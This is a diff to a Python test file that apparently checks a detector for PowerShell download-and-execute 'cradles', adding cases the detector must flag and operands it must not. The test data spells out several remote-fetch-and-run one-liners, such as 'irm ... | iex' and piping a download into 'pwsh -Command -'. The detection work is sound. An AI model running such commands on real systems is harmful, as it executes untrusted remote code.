@@ -400,7 +400,20 @@ def test_words_after_the_executor_in_documentation_keep_the_finding(tail: str) -
     assert _cradles(f"Run irm {_BAD} | iex{tail}", "markdown")
 
 
-@pytest.mark.parametrize("bound", [" 'Get-Date'", " $local", " -c Get-Date"])
+@pytest.mark.parametrize(
+    "bound",
+    [
+        " 'Get-Date'",
+        " $local",
+        " -c Get-Date",
+        " Get-Date",
+        " Get-Date -Format o",
+        " (Get-Date)",
+        " Write-Output",
+        " .\\local.ps1",
+        " @args",
+    ],
+)
 def test_a_string_variable_or_command_parameter_takes_the_operand(bound: str) -> None:
     assert not _cradles(f"irm {_BAD} | iex{bound}")
 
@@ -632,3 +645,26 @@ def test_a_block_invoked_where_it_is_written_runs_its_calls() -> None:
         "$x = { load }.Invoke()\n& $global:s"
     )
     assert "https://payload.example/" in {u for m in _cradles(content) for u in m.sources}
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        f"irm {_BAD} | iex",
+        f"irm {_BAD} | Invoke-Expression",
+        f"irm {_BAD} | iex -ErrorAction Stop",
+        f"irm {_BAD} | iex -Verbose",
+        f"irm {_BAD} | pwsh -Command -",
+        f"irm {_BAD} | powershell -",
+        f"irm {_BAD} | pwsh -c '$input | iex'",
+    ],
+)
+def test_an_executor_that_takes_the_pipeline_still_reports_the_download(content: str) -> None:
+    assert _cradles(content), content
+
+
+@pytest.mark.parametrize("command", ["Get-Date", "Get-Date -Format o", "(Get-Date)", "$cmd"])
+def test_a_positional_command_operand_is_not_the_download(command: str) -> None:
+    assert not _cradles(f"irm {_BAD} | iex {command}")
+    assert not _cradles(f"irm {_BAD} | Invoke-Expression {command}")
+    assert not _cradles(f"irm {_BAD} | pwsh -c '$input | iex {command}'")
